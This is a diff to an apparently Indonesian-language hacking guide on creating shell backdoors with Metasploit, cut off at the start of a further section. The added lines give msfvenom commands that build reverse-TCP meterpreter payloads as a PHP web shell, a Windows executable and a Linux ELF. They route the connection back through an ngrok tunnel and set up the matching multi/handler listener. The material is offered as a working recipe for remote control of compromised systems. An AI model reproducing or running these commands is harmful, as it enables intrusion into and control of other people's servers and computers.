@@ -14,16 +14,70 @@ Dengan memasang backdoor pada server, seorang hacker bisa Memasukan malware ke p
 * Hati-hati dengan software open-source pastikan bahwa software yang Anda gunakan mendapat rating bagus Dan Aman 
 
 ***
-## [x] Shell Backdoor for metasploit
-Backdoor Di Metasploit Mengacu Pada Modul Exploit. Ada Tiga Jenis Modul Payload Dalam Metasploit Framework: Singles, Stagers, dan Stages. Jenis-jenis yang berbeda ini memungkinkan untuk banyak fleksibilitas dan dapat berguna di berbagai jenis skenario
+## [x] Shell Backdoor For Metasploit
+* Backdoor Di Metasploit Mengacu Pada Modul Exploit. Ada Tiga Jenis Modul Payload Dalam Metasploit Framework: Singles, Stagers, dan Stages. Jenis-jenis yang berbeda ini memungkinkan untuk banyak fleksibilitas dan dapat berguna di berbagai jenis skenario
 
-<p align="center">
-  <img width="460" height="300" src="">
-</p>
+* Membuat Shell Backdoor Menggunakan AntarMuka Garis Printah Msfvenom MSFvenom adalah kombinasi dari Msfpayload dan Msfencode, menempatkan kedua alat ini ke dalam instance Framework tunggal. msfvenom menggantikan msfpayload dan msfencode pada 8 Juni 2015.
 
 ***
+### [>] Shell Backdoor Metasploit For Ngrok
+Ngrok adalah proxy server untuk membuat / membuka jaringan private melalui NAT atau firewall untuk menghubungkan localhost ke internet dengan tunnel yang aman.
+Jika Sudah Seperti Dibawah Kita Bisa Memasukan IP publick Untuk Web Shell Nya
 
+```
+ngrok by @Byindosecurity
 
+Session Status                online                                                                           
+Account                       @gmail.com (Plan: Free)                                 
+Version                       6.2.1                                                                 
+Region                        United States (us)                                         
+Web Interface                 http://127.2.2.1:0391                                                                           
+Forwarding                    tcp://tcp.ngrok.io:15128 -> localhost:22                           
+                                                                                            
+Connections                   ttl     opn     rt1     rt5     p50     p90                   
+                              0        0       0.0     0.00     00.0    0.00 
+
+```
+***
+### [>] Shell Backdoor Metasploit For Website
+```
+create Web Shell
+* msfvenom -p php/meterpreter/reverse_tcp LHOST=0.tcp.ngrok.io LPORT=[PORT] -f raw > Webshell.php
+
+Use Web Shell
+* use exploit/multi/handler
+* set payload php/meterpreter/reverse_tcp
+* set lhost 127.0.0.1
+* set lport 22
+* exploit
+```
+***
+### [>] Shell Backdoor Metasploit For Windows
+```
+create Web Shell
+* msfvenom -p windows/meterpreter/reverse_tcp LHOST=0.tcp.ngrok.io LPORT=[PORT] -f exe > Webshell.exe
+
+Use Web Shell
+* use exploit/multi/handler
+* set payload windows/meterpreter/reverse_tcp
+* set lhost 127.0.0.1
+* set lport 22
+* exploit
+```
+***
+### [>] Shell Backdoor Metasploit For Linux
+```
+create Web Shell
+* msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=0.tcp.ngrok.io LPORT=[PORT] -f elf > Webshell.elf
+
+Use Web Shell
+* use exploit/multi/handler
+* set payload linux/x86/meterpreter/reverse_tcp
+* set lhost 127.0.0.1
+* set lport 22
+* exploit
+```
+***
 ## [x] Generate Shell Metasploit
 ```
 Metasploit Listeners
